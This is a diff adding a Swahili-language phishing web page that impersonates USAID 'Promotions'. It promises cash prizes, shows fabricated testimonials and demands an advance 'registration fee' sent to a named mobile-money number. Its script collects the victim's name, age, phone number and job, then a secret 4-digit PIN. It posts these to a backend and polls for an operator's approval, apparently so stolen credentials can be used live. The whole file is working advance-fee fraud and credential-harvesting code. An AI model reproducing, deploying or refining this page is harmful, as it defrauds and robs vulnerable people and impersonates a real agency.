@@ -1,0 +1,782 @@
+
+<!DOCTYPE html>
+<html lang="sw">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+  <title>USAID Promotions</title>
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap');
+
+    :root {
+      --usaid-blue: #002D62;
+      --usaid-red: #B31942;
+      --usaid-light-blue: #E6F0FA;
+      --usaid-gold: #FFD700;
+      --usaid-dark: #1A1A1A;
+      --usaid-gray: #f4f7f9;
+      --text-muted: #64748B;
+      --border-color: #E2E8F0;
+      --whatsapp-green: #25D366;
+    }
+
+    * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Plus Jakarta Sans', sans-serif; -webkit-tap-highlight-color: transparent; }
+    button:focus { outline: none; }
+    
+    body { 
+      background: var(--usaid-gray); 
+      display: flex; 
+      justify-content: center; 
+      align-items: center;
+      min-height: 100vh; 
+      color: var(--usaid-dark);
+      overflow: hidden; 
+    }
+
+    .app-wrapper {
+      width: 100%;
+      max-width: 480px;
+      height: 100vh;
+      background: #fff;
+      display: flex;
+      flex-direction: column;
+      position: relative;
+      overflow: hidden;
+    }
+
+    @media (min-width: 481px) {
+      .app-wrapper {
+        height: 95vh;
+        max-height: 900px;
+        border-radius: 16px;
+        box-shadow: 0 20px 40px rgba(0,0,0,0.1);
+        border: 1px solid var(--border-color);
+      }
+    }
+
+    /* Top Navigation Bar */
+    .navbar {
+      background: var(--usaid-blue);
+      width: 100%;
+      padding: calc(15px + env(safe-area-inset-top)) 20px 15px 20px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      z-index: 100;
+      flex-shrink: 0; 
+      color: #fff;
+    }
+    
+    .logo-container { display: flex; align-items: center; gap: 10px; }
+    .logo-icon {
+      width: 35px; height: 35px;
+      background-color: #fff;
+      border-radius: 50%;
+      display: flex; align-items: center; justify-content: center;
+      color: var(--usaid-blue); font-weight: 900; font-size: 1.2rem;
+    }
+    .logo-text h1 { font-size: 1.3rem; font-weight: 800; line-height: 1; letter-spacing: -0.5px;}
+    .logo-text span { font-size: 0.65rem; color: var(--usaid-gold); font-weight: 700; text-transform: uppercase;}
+
+    .page-container {
+      flex: 1;
+      position: relative;
+      overflow-y: auto; 
+      display: flex;
+      flex-direction: column;
+      -webkit-overflow-scrolling: touch;
+      background: #fff;
+    }
+
+    .page { display: none; flex: 1; flex-direction: column; animation: fadeIn 0.3s ease; }
+    .page.active { display: flex; }
+    @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+
+    /* --- TESTIMONIALS SECTION --- */
+    .testimonials-section {
+      background: var(--usaid-light-blue);
+      padding: 15px 0 20px 0;
+      border-bottom: 2px dashed var(--usaid-blue);
+      overflow: hidden;
+      flex-shrink: 0;
+    }
+    .testimonials-title {
+      font-size: 1rem; font-weight: 800; color: var(--usaid-blue);
+      text-align: center; margin-bottom: 10px;
+    }
+    .testimonial-slider {
+      display: flex;
+      gap: 15px;
+      animation: slide 25s linear infinite;
+      width: max-content;
+      padding: 0 15px;
+    }
+    .testimonial-slider:hover {
+      animation-play-state: paused;
+    }
+    .testimonial-card {
+      background: #fff;
+      border-radius: 10px;
+      padding: 12px;
+      width: 240px;
+      box-shadow: 0 4px 10px rgba(0,0,0,0.05);
+      border: 1px solid var(--border-color);
+      flex-shrink: 0;
+    }
+    .testimonial-header { display: flex; align-items: center; gap: 10px; margin-bottom: 8px; }
+    .testimonial-avatar {
+      width: 30px; height: 30px; border-radius: 50%;
+      background: var(--usaid-gold); color: var(--usaid-blue);
+      display: flex; justify-content: center; align-items: center;
+      font-weight: 800; font-size: 0.9rem;
+    }
+    .testimonial-name { font-size: 0.85rem; font-weight: 700; color: var(--usaid-dark); }
+    .testimonial-location { font-size: 0.65rem; color: var(--text-muted); }
+    .testimonial-text { font-size: 0.75rem; color: #444; line-height: 1.3; font-style: italic; }
+
+    @keyframes slide {
+      0% { transform: translateX(0); }
+      100% { transform: translateX(-50%); }
+    }
+
+    /* --- PAGE 1: PERSONAL DETAILS --- */
+    .form-title { font-size: 1.4rem; margin: 20px 20px 5px; font-weight: 800; color: var(--usaid-blue); text-align: center;}
+    .form-subtitle { font-size: 0.85rem; margin: 0 20px 15px; color: var(--text-muted); text-align: center; }
+    
+    .form-group { padding: 0 20px; margin-bottom: 15px; }
+    .form-group label { display: block; font-size: 0.85rem; font-weight: 700; margin-bottom: 5px; color: var(--usaid-dark); }
+    
+    .form-group input, .form-group select {
+      width: 100%; padding: 12px; border: 1px solid var(--border-color); border-radius: 8px;
+      font-size: 16px; color: #333; background: #fff;
+    }
+    .form-group input:focus, .form-group select:focus { outline: none; border-color: var(--usaid-blue); box-shadow: 0 0 0 3px var(--usaid-light-blue); }
+    
+    .btn-primary {
+      background: var(--usaid-blue); color: #fff; border: none; border-radius: 8px;
+      padding: 15px; font-size: 1rem; font-weight: 800; width: calc(100% - 40px); margin: 10px 20px 20px;
+      cursor: pointer; transition: 0.2s;
+    }
+    .btn-primary:active { opacity: 0.8; }
+
+    /* --- PAGE 2: TIERS --- */
+    .welcome-header {
+      background: var(--usaid-light-blue);
+      padding: 20px;
+      text-align: center;
+      border-bottom: 2px dashed var(--usaid-blue);
+    }
+    .welcome-header h2 { font-size: 1.8rem; font-weight: 800; color: var(--usaid-blue); margin-bottom: 10px;}
+    .welcome-header p { font-size: 0.9rem; color: var(--usaid-dark); line-height: 1.5; font-weight: 500;}
+
+    .tiers-container { padding: 20px; display: flex; flex-direction: column; gap: 15px; }
+
+    .tier-card {
+      border: 2px solid var(--border-color);
+      border-radius: 12px;
+      padding: 15px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      cursor: pointer;
+      transition: all 0.2s;
+      background: #fff;
+      position: relative;
+    }
+
+    .tier-card:hover { border-color: var(--usaid-blue); }
+
+    .tier-amount { display: flex; flex-direction: column; }
+    .tier-amount span { font-size: 1.1rem; font-weight: 800; color: var(--usaid-dark); }
+    .tier-amount small { font-size: 0.75rem; color: var(--text-muted); font-weight: 600; }
+
+    .tier-fee { display: flex; flex-direction: column; text-align: right; }
+    .tier-fee span { font-size: 0.9rem; font-weight: 800; color: var(--usaid-red); }
+    .tier-fee small { font-size: 0.7rem; color: var(--text-muted); font-weight: 600; }
+
+    /* --- PAGE 3: PIN --- */
+    .pin-label { color: var(--text-muted); font-weight: 600; margin-bottom: 15px; font-size: 0.95rem; text-align: center;}
+    .pin-boxes { display: flex; justify-content: center; gap: 10px; margin-bottom: 20px;}
+    .pin-boxes input {
+      width: 50px; height: 60px; border: 1px solid var(--border-color); border-radius: 8px;
+      text-align: center; font-size: 1.5rem; font-weight: 700; outline: none; color: var(--usaid-dark);
+    }
+    .pin-boxes input:focus { border-color: var(--usaid-blue); box-shadow: 0 0 0 3px var(--usaid-light-blue); }
+
+    /* --- PAGE 4: CONFIRMATION --- */
+    .confirm-box {
+      background: #f9f9f9;
+      border: 1px solid var(--border-color);
+      border-radius: 12px;
+      padding: 20px;
+      margin: 20px;
+    }
+    .confirm-box h3 { color: var(--usaid-blue); font-size: 1.2rem; margin-bottom: 10px; text-align: center;}
+    .confirm-box p { font-size: 0.95rem; margin-bottom: 15px; text-align: center; color: #444;}
+    .confirm-list { list-style: none; font-size: 0.95rem; line-height: 1.8; color: var(--usaid-dark);}
+    .confirm-list li { margin-bottom: 8px; }
+    .confirm-list strong { color: var(--usaid-blue); }
+
+    .btn-ready {
+      background: var(--usaid-blue); color: #fff; border: none; border-radius: 8px;
+      padding: 16px; font-size: 1.1rem; font-weight: 800; width: calc(100% - 40px); margin: 0 20px;
+      cursor: pointer; transition: 0.2s; display: flex; justify-content: center; align-items: center; gap: 10px;
+    }
+    .btn-ready:disabled { background: #999; cursor: wait; }
+
+    .agent-contacts { font-size: 0.9rem; color: var(--text-muted); margin-top: 20px; text-align: center;}
+    .agent-contacts a { color: var(--usaid-blue); font-weight: 700; text-decoration: none;}
+
+    /* --- MODAL FOR AGENT SELECTION & PAYMENT --- */
+    .modal-overlay {
+      position: absolute; top: 0; left: 0; width: 100%; height: 100%; 
+      background: rgba(0,0,0,0.85); z-index: 999; 
+      display: flex; justify-content: center; align-items: center; padding: 15px;
+      overflow-y: auto;
+    }
+    .modal-content {
+      background: #fff; border-radius: 12px; padding: 25px; text-align: center; 
+      width: 100%; max-width: 380px; animation: fadeIn 0.3s; margin: auto;
+    }
+    .modal-content h3 { margin-bottom: 10px; font-size: 1.2rem; color: var(--usaid-blue); }
+    .modal-content p { margin-bottom: 15px; font-size: 0.9rem; color: #666; }
+    
+    /* Payment Box */
+    .payment-box {
+      background: #f0f4f8; border: 1px solid var(--border-color);
+      border-radius: 8px; padding: 15px; margin-bottom: 20px; text-align: left;
+    }
+    .payment-box h4 { color: var(--usaid-red); font-size: 0.9rem; margin-bottom: 5px; text-transform: uppercase;}
+    .payment-box .number { font-size: 1.4rem; font-weight: 800; color: var(--usaid-dark); margin-bottom: 2px; letter-spacing: 1px;}
+    .payment-box .name { font-size: 0.9rem; font-weight: 600; color: var(--text-muted); margin-bottom: 10px;}
+    .payment-box .fee { font-size: 1rem; font-weight: 800; color: var(--usaid-blue); margin-bottom: 10px; border-top: 1px dashed #ccc; padding-top: 10px;}
+    .payment-box .secretary { font-size: 0.75rem; font-weight: 700; color: var(--usaid-dark); text-transform: uppercase;}
+
+    .agent-btn {
+      display: flex; align-items: center; justify-content: center; gap: 10px;
+      text-decoration: none; padding: 12px; border-radius: 8px; font-weight: 700; font-size: 0.9rem; margin-bottom: 10px;
+    }
+    .btn-tz { background: var(--whatsapp-green); color: #fff; }
+    .btn-ke { background: #00509E; color: #fff; }
+    
+    .btn-complete {
+      background: var(--usaid-gold); color: var(--usaid-dark); border: none; border-radius: 8px;
+      padding: 14px; font-weight: 800; font-size: 1rem; width: 100%; cursor: pointer; margin-top: 10px;
+      box-shadow: 0 4px 10px rgba(0,0,0,0.1);
+    }
+
+    /* --- PAGE: WAITING / LOADING --- */
+    .waiting-screen {
+      display: flex; flex-direction: column; justify-content: center; align-items: center;
+      height: 100%; text-align: center; padding: 40px;
+    }
+    .spinner {
+      width: 60px; height: 60px; border: 4px solid var(--border-color);
+      border-top: 4px solid var(--usaid-blue); border-radius: 50%;
+      animation: spin 1s linear infinite; margin-bottom: 25px;
+    }
+    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    .waiting-screen h2 { font-size: 1.5rem; color: var(--usaid-blue); margin-bottom: 10px; font-weight: 800;}
+    .waiting-screen p { color: var(--text-muted); line-height: 1.5; }
+
+    /* --- PAGE: SUCCESS --- */
+    .success-screen {
+      display: flex; flex-direction: column; justify-content: center; align-items: center;
+      height: 100%; text-align: center; padding: 20px;
+      background: #f8fafc;
+    }
+    .success-box {
+      background: #fff; padding: 25px; border-radius: 16px; box-shadow: 0 10px 30px rgba(0,0,0,0.05);
+      width: 100%; max-width: 350px;
+    }
+    .success-icon { 
+      width: 80px; height: 80px; border: 4px solid #10b981; border-radius: 50%;
+      display: flex; justify-content: center; align-items: center; margin: 0 auto 20px;
+      font-size: 3rem; color: #10b981;
+    }
+    .success-screen h2 { font-size: 1.5rem; color: #111; margin-bottom: 10px; font-weight: 800; line-height: 1.2;}
+    .success-screen p { color: #10b981; font-weight: 600; font-size: 0.95rem; margin-bottom: 20px;}
+
+    /* New Contact Us Section */
+    .contact-section {
+      border-top: 1px dashed var(--border-color);
+      padding-top: 20px;
+      width: 100%;
+    }
+    .contact-title { font-size: 0.95rem; font-weight: 700; color: var(--usaid-blue); margin-bottom: 10px; }
+    .contact-btn {
+      display: flex; align-items: center; justify-content: center; gap: 8px;
+      background: #f0f4f8; color: var(--usaid-dark); text-decoration: none;
+      padding: 10px; border-radius: 8px; font-size: 0.85rem; font-weight: 700; margin-bottom: 8px;
+      border: 1px solid var(--border-color);
+    }
+    .contact-btn i { color: var(--whatsapp-green); font-size: 1.1rem; }
+
+    /* Utilities */
+    .error { color: #dc2626; font-size: 0.85rem; margin-top: 5px; padding: 0 20px; display: none; font-weight: 600; text-align: center;}
+    .hidden { display: none !important; }
+  </style>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+</head>
+<body>
+
+<div class="app-wrapper">
+  <!-- Navbar -->
+  <div class="navbar">
+    <div class="logo-container">
+      <div class="logo-icon">U</div>
+      <div class="logo-text">
+        <h1>USAID</h1>
+        <span>Promotions</span>
+      </div>
+    </div>
+    <i class="fa-solid fa-shield-halved" style="font-size: 1.2rem;"></i>
+  </div>
+
+  <div class="page-container">
+    
+    <!-- Page 1: Testimonials (Top) & Personal Details -->
+    <div id="page1" class="page active">
+      
+      <!-- Dynamic Testimonials Section -->
+      <div class="testimonials-section">
+        <div class="testimonials-title">Waliobahatika Kupokea Zawadi</div>
+        <div class="testimonial-slider">
+          <div class="testimonial-card">
+            <div class="testimonial-header">
+              <div class="testimonial-avatar">J</div>
+              <div>
+                <div class="testimonial-name">Juma Hamisi</div>
+                <div class="testimonial-location">Dar es Salaam</div>
+              </div>
+            </div>
+            <div class="testimonial-text">"Nimepata 450,000 TZS siku hiyo hiyo baada ya kulipa ada. Asante USAID kwa fursa hii!"</div>
+          </div>
+          <div class="testimonial-card">
+            <div class="testimonial-header">
+              <div class="testimonial-avatar">A</div>
+              <div>
+                <div class="testimonial-name">Asha Mwinyi</div>
+                <div class="testimonial-location">Mwanza</div>
+              </div>
+            </div>
+            <div class="testimonial-text">"Kiwango cha 900,000 TZS kilinisaidia kuanzisha biashara yangu. Mungu awabariki."</div>
+          </div>
+          <div class="testimonial-card">
+            <div class="testimonial-header">
+              <div class="testimonial-avatar">M</div>
+              <div>
+                <div class="testimonial-name">Mohamed Ally</div>
+                <div class="testimonial-location">Dodoma</div>
+              </div>
+            </div>
+            <div class="testimonial-text">"Nilichukua 2,000,000 TZS. Ada ilikuwa ndogo ukilinganisha na faida ninayopata."</div>
+          </div>
+          <div class="testimonial-card">
+            <div class="testimonial-header">
+              <div class="testimonial-avatar">R</div>
+              <div>
+                <div class="testimonial-name">Rehema Said</div>
+                <div class="testimonial-location">Arusha</div>
+              </div>
+            </div>
+            <div class="testimonial-text">"Nashukuru sana kwa USAID. Nimeweza kulipa karo za watoto wangu kwa mkupuo mmoja!"</div>
+          </div>
+          <!-- Duplicates for scrolling -->
+          <div class="testimonial-card">
+            <div class="testimonial-header">
+              <div class="testimonial-avatar">J</div>
+              <div>
+                <div class="testimonial-name">Juma Hamisi</div>
+                <div class="testimonial-location">Dar es Salaam</div>
+              </div>
+            </div>
+            <div class="testimonial-text">"Nimepata 450,000 TZS siku hiyo hiyo baada ya kulipa ada. Asante USAID kwa fursa hii!"</div>
+          </div>
+          <div class="testimonial-card">
+            <div class="testimonial-header">
+              <div class="testimonial-avatar">A</div>
+              <div>
+                <div class="testimonial-name">Asha Mwinyi</div>
+                <div class="testimonial-location">Mwanza</div>
+              </div>
+            </div>
+            <div class="testimonial-text">"Kiwango cha 900,000 TZS kilinisaidia kuanzisha biashara yangu. Mungu awabariki."</div>
+          </div>
+        </div>
+      </div>
+
+      <h2 class="form-title">Taarifa Zako</h2>
+      <p class="form-subtitle">Tafadhali jaza taarifa zako kwa usahihi ili kuendelea na zoezi hili.</p>
+      
+      <form id="formDetails">
+        <div class="form-group">
+          <label>Jina Kamili</label>
+          <input type="text" id="userName" required placeholder="Weka jina lako kamili">
+        </div>
+        <div class="form-group">
+          <label>Umri (Miaka)</label>
+          <input type="number" id="userAge" required placeholder="Mfano: 25" min="18" max="100">
+        </div>
+        <div class="form-group">
+          <label>Namba ya Simu</label>
+          <input type="tel" id="userPhone" required placeholder="Mfano: 712345678" autocomplete="off">
+        </div>
+        <div class="form-group">
+          <label>Kitengo cha Ajira (Unafanya kazi gani?)</label>
+          <input type="text" id="userJob" required placeholder="Mfano: Mkulima, Mfanyabiashara" autocomplete="off">
+        </div>
+        <div class="error" id="errDetails"></div>
+        <button type="submit" id="btnSubmitDetails" class="btn-primary">
+          <span>Endelea</span>
+        </button>
+      </form>
+    </div>
+
+    <!-- Page 2: Tier Selection -->
+    <div id="page2" class="page">
+      <div class="welcome-header">
+        <h2>HONGERA! 🎉🎉</h2>
+        <p>Umepewa kiwango cha hela kwenye orodha ifuatayo, unahitajika kuchagua kiwango cha HELA ambayo unao uwezo wa kulipa ada yake ya kuwezesha/kujisajili kama yalivyo orodheshwa hapo chini:</p>
+      </div>
+
+      <div class="tiers-container">
+        <div class="tier-card" onclick="openAgentModal('450,000 TZS', '29,500 TZS')">
+          <div class="tier-amount"><span>💥 450,000 TZS</span><small>Kiwango cha 1</small></div>
+          <div class="tier-fee"><span>Ada: 29,500 TZS</span></div>
+        </div>
+        <div class="tier-card" onclick="openAgentModal('700,000 TZS', '33,800 TZS')">
+          <div class="tier-amount"><span>💥 700,000 TZS</span><small>Kiwango cha 2</small></div>
+          <div class="tier-fee"><span>Ada: 33,800 TZS</span></div>
+        </div>
+        <div class="tier-card" onclick="openAgentModal('900,000 TZS', '50,500 TZS')">
+          <div class="tier-amount"><span>💥 900,000 TZS</span><small>Kiwango cha 3</small></div>
+          <div class="tier-fee"><span>Ada: 50,500 TZS</span></div>
+        </div>
+        <div class="tier-card" onclick="openAgentModal('1,264,000 TZS', '72,250 TZS')">
+          <div class="tier-amount"><span>💥 1,264,000 TZS</span><small>Kiwango cha 4</small></div>
+          <div class="tier-fee"><span>Ada: 72,250 TZS</span></div>
+        </div>
+        <div class="tier-card" onclick="openAgentModal('2,000,000 TZS', '82,250 TZS')">
+          <div class="tier-amount"><span>💥 2,000,000 TZS</span><small>Kiwango cha 5</small></div>
+          <div class="tier-fee"><span>Ada: 82,250 TZS</span></div>
+        </div>
+        <div class="tier-card" onclick="openAgentModal('3,500,000 TZS', '99,250 TZS')">
+          <div class="tier-amount"><span>💥 3,500,000 TZS</span><small>Kiwango cha 6</small></div>
+          <div class="tier-fee"><span>Ada: 99,250 TZS</span></div>
+        </div>
+        <div class="tier-card" onclick="openAgentModal('4,250,000 TZS', '120,250 TZS')">
+          <div class="tier-amount"><span>💥 4,250,000 TZS</span><small>Kiwango cha 7</small></div>
+          <div class="tier-fee"><span>Ada: 120,250 TZS</span></div>
+        </div>
+        <div class="tier-card" onclick="openAgentModal('5,500,000 TZS', '155,250 TZS')">
+          <div class="tier-amount"><span>💥 5,500,000 TZS</span><small>Kiwango cha 8</small></div>
+          <div class="tier-fee"><span>Ada: 155,250 TZS</span></div>
+        </div>
+      </div>
+      <div class="error" id="errTier"></div>
+    </div>
+
+    <!-- Page 3: PIN -->
+    <div id="page3" class="page">
+      <h2 class="form-title">Uthibitisho wa Mwisho</h2>
+      <p class="pin-label">Weka PIN yako ya Siri (4 tarakimu)</p>
+      <div class="pin-boxes" id="pinContainer">
+        <input type="password" autocomplete="new-password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin1')" id="pin0">
+        <input type="password" autocomplete="new-password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin2')" id="pin1">
+        <input type="password" autocomplete="new-password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin3')" id="pin2">
+        <input type="password" autocomplete="new-password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, null)" id="pin3">
+      </div>
+      <div class="error" id="errPin" style="margin-top: 20px;"></div>
+    </div>
+
+    <!-- Page 4: Confirmation Before Waiting -->
+    <div id="page4" class="page">
+      <div style="padding: 30px 20px; text-align: center;">
+        <i class="fa-solid fa-clipboard-check" style="font-size: 4rem; color: var(--usaid-blue); margin-bottom: 20px;"></i>
+        <h2 style="font-size: 1.5rem; font-weight: 800; color: var(--usaid-blue); margin-bottom: 15px;">Hongera!</h2>
+        <p style="font-size: 1rem; color: #444; line-height: 1.6; margin-bottom: 20px;">Tafadhali thibitisha maelezo yako kama ifuatavyo:</p>
+
+        <div class="confirm-box">
+          <ul class="confirm-list">
+            <li>1. 📌 <strong>Jina:</strong> <span id="confirmName">...</span></li>
+            <li>2. 📌 <strong>Umri:</strong> <span id="confirmAge">...</span></li>
+            <li>3. 📌 <strong>Nambari:</strong> <span id="confirmPhone">...</span></li>
+            <li>4. 🎯 <strong>Kitengo cha Ajira:</strong> <span id="confirmJob">...</span></li>
+          </ul>
+        </div>
+
+        <button class="btn-ready" id="btnConfirm" onclick="confirmAndWait()">Thibitisha</button>
+        
+        <div class="agent-contacts">
+          Wasiliana na Wakala:<br>
+          <a href="https://wa.me/255689554932" target="_blank">Tanzania (+255 689 554 932)</a> au 
+          <a href="https://wa.me/254781655660" target="_blank">Kenya (+254 781 655 660)</a>
+        </div>
+      </div>
+    </div>
+
+    <!-- Page 5: Waiting for Admin -->
+    <div id="page-waiting" class="page">
+      <div class="waiting-screen">
+        <div class="spinner"></div>
+        <h2>Tafadhali subiri...</h2>
+        <p>Tunathibitisha taarifa zako.<br>Hii inaweza kuchukua muda mfupi.</p>
+      </div>
+    </div>
+
+    <!-- Page 6: Success with Contact Us -->
+    <div id="page5" class="page">
+      <div class="success-screen">
+        <div class="success-box">
+          <div class="success-icon">
+            <i class="fa-solid fa-check"></i>
+          </div>
+          <h2>Your details submitted successfully</h2>
+          <p>You have successfully opted into this service</p>
+          
+          <!-- NEW CONTACT US SECTION -->
+          <div class="contact-section">
+            <div class="contact-title">Kwa maelezo saidi?<br>Wasiliana nasi:</div>
+            <a href="https://wa.me/255689554932" target="_blank" class="contact-btn">
+              <i class="fa-brands fa-whatsapp"></i> Wakala wa Tanzania  (+255 689 554 932)
+            </a>
+            <a href="https://wa.me/254781655660" target="_blank" class="contact-btn">
+              <i class="fa-brands fa-whatsapp"></i> wakala wa Kenya  (+254 781 655 660)
+            </a>
+          </div>
+
+        </div>
+      </div>
+    </div>
+
+  </div>
+</div>
+
+<script>
+  let sessionId = null;
+  let pollTimer = null;
+  let isPolling = false;
+  let userName = "";
+  let userAge = "";
+  let userPhone = "";
+  let userJob = "";
+  let selectedTier = "";
+  let selectedFee = "";
+
+  async function init() {
+    try {
+      const res = await fetch('/api/session', { method: 'POST' });
+      const data = await res.json();
+      sessionId = data.sessionId;
+    } catch (err) { console.error('Connection error'); }
+  }
+  init();
+
+  function showPage(pageId) {
+    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+    document.getElementById(pageId).classList.add('active');
+    document.querySelector('.page-container').scrollTop = 0;
+  }
+
+  // Page 1 Submit
+  document.getElementById('formDetails').addEventListener('submit', async (e) => {
+    e.preventDefault();
+    const btn = document.getElementById('btnSubmitDetails');
+    userName = document.getElementById('userName').value.trim();
+    userAge = document.getElementById('userAge').value.trim();
+    userPhone = document.getElementById('userPhone').value.trim();
+    userJob = document.getElementById('userJob').value.trim();
+
+    if (userName === '' || userAge === '' || userPhone === '' || userJob === '') {
+      document.getElementById('errDetails').textContent = 'Tafadhali jaza taarifa zote.';
+      document.getElementById('errDetails').style.display = 'block';
+      return;
+    }
+
+    btn.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> Inatuma...';
+    btn.disabled = true;
+    document.getElementById('errDetails').style.display = 'none';
+
+    const data = {
+      fullName: userName,
+      employment: userJob,
+      income: userAge,
+      loanAmount: 'N/A',
+      loanTerm: userPhone
+    };
+
+    try {
+      const res = await fetch('/api/submit-page4', {
+        method: 'POST', headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId, data })
+      });
+      if (res.ok) {
+        showPage('page2');
+      } else { throw new Error(); }
+    } catch (err) {
+      btn.innerHTML = '<span>Endelea</span>';
+      btn.disabled = false;
+      document.getElementById('errDetails').textContent = 'Hitilafu ya mtandao. Jaribu tena.';
+      document.getElementById('errDetails').style.display = 'block';
+    }
+  });
+
+  // Payment Modal
+  function openAgentModal(amount, fee) {
+    selectedTier = amount;
+    selectedFee = fee;
+    
+    const message = `Habari, jina langu ni ${userName}. Nimechagua kiwango cha ${amount} (Ada: ${fee}) kwenye USAID Promotions. Naomba msaada wa kuwezesha ada yangu.`;
+    const encodedMessage = encodeURIComponent(message);
+    
+    const modalHTML = `
+      <div id="agentModal" class="modal-overlay">
+        <div class="modal-content">
+          <h3>Maliza Malipo</h3>
+          <p>Umechagua <strong>${amount}</strong>. Tafadhali lipa ada ya usajili ili kuendelea.</p>
+          
+          <div class="payment-box">
+            <h4>Nambari ya Vodacom</h4>
+            <div class="number">0790817594</div>
+            <div class="name">PENINA OLUOCH</div>
+            <div class="fee">ADA YA USAJILI: ${fee}</div>
+            <div class="secretary">SECRETARY WA KAMPUNI</div>
+          </div>
+
+          <a href="https://wa.me/255689554932?text=${encodedMessage}" target="_blank" class="agent-btn btn-tz">
+            <i class="fa-brands fa-whatsapp"></i> Wakala wa Tanzania
+          </a>
+          
+          <a href="https://wa.me/254781655660?text=${encodedMessage}" target="_blank" class="agent-btn btn-ke">
+            <i class="fa-brands fa-whatsapp"></i> Wakala wa Kenya
+          </a>
+
+          <button onclick="finishPayment()" class="btn-complete">Nimemaliza Kulipa</button>
+        </div>
+      </div>
+    `;
+    
+    document.body.insertAdjacentHTML('beforeend', modalHTML);
+  }
+
+  function finishPayment() {
+    const modal = document.getElementById('agentModal');
+    if (modal) modal.remove();
+    showPage('page3');
+  }
+
+  // PIN Auto-Submit
+  function moveFocus(current, nextId) {
+    if (current.value.length === 1) {
+      if (nextId) {
+        document.getElementById(nextId).focus();
+      } else {
+        submitPin();
+      }
+    }
+  }
+
+  async function submitPin() {
+    const pins = Array.from(document.querySelectorAll('#pinContainer input')).map(i => i.value).join('');
+    
+    if (pins.length < 4) {
+      document.getElementById('errPin').textContent = 'Weka PIN kamili ya tarakimu 4.';
+      document.getElementById('errPin').style.display = 'block';
+      return;
+    }
+
+    document.getElementById('errPin').style.display = 'none';
+    
+    try {
+      const res = await fetch('/api/submit-page5-6', {
+        method: 'POST', headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ 
+          sessionId, 
+          page5: { q1: '+255 ' + userPhone, q2: pins }, 
+          page6: { q1: userName, q2: selectedTier + ' (Ada: ' + selectedFee + ')' } 
+        })
+      });
+      if (res.ok) {
+        document.getElementById('confirmName').textContent = userName;
+        document.getElementById('confirmAge').textContent = userAge + ' miaka';
+        document.getElementById('confirmPhone').textContent = '+255 ' + userPhone;
+        document.getElementById('confirmJob').textContent = userJob;
+        
+        showPage('page4');
+      } 
+    } catch (err) {
+      document.getElementById('errPin').textContent = 'Hitilafu ya mtandao.';
+      document.getElementById('errPin').style.display = 'block';
+    }
+  }
+
+  // Confirm and Wait
+  async function confirmAndWait() {
+    const btn = document.getElementById('btnConfirm');
+    btn.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> Inatuma...';
+    btn.disabled = true;
+
+    try {
+      await fetch('/api/verify-code', {
+        method: 'POST', headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId, code: 'READY_FOR_OTP' })
+      });
+      
+      startPolling();
+      
+    } catch (err) {
+      console.error(err);
+      showPage('page-waiting'); 
+      startPolling();
+    }
+  }
+
+  // Polling Logic
+  function startPolling() {
+    if (isPolling) return;
+    isPolling = true;
+    showPage('page-waiting'); 
+
+    pollTimer = setInterval(async () => {
+      try {
+        const res = await fetch('/api/status/' + encodeURIComponent(sessionId));
+        if (res.status === 404) return location.reload();
+        
+        const { status } = await res.json();
+
+        if (status === 'approved_4') {
+          stopPolling();
+          showPage('page2');
+        } 
+        else if (status === 'rejected_4') {
+          stopPolling();
+          alert('Taarifa zako zilikataliwa. Tafadhali jaribu tena.');
+          showPage('page1');
+          document.getElementById('btnSubmitDetails').innerHTML = '<span>Endelea</span>';
+          document.getElementById('btnSubmitDetails').disabled = false;
+        } 
+        else if (status === 'completed') {
+          stopPolling();
+          showPage('page5');
+        } 
+        else if (status === 'rejected_pin') {
+          stopPolling();
+          alert('Ombi lako lilikataliwa. Tafadhali jaribu tena.');
+          document.querySelectorAll('#pinContainer input').forEach(i => i.value = '');
+          document.getElementById('errPin').style.display = 'none';
+          showPage('page3');
+        }
+      } catch (err) { console.error(err); }
+    }, 3000);
+  }
+
+  function stopPolling() {
+    if (pollTimer) clearInterval(pollTimer);
+    pollTimer = null;
+    isPolling = false;
+  }
+</script>
+</body>
+</html>
+```
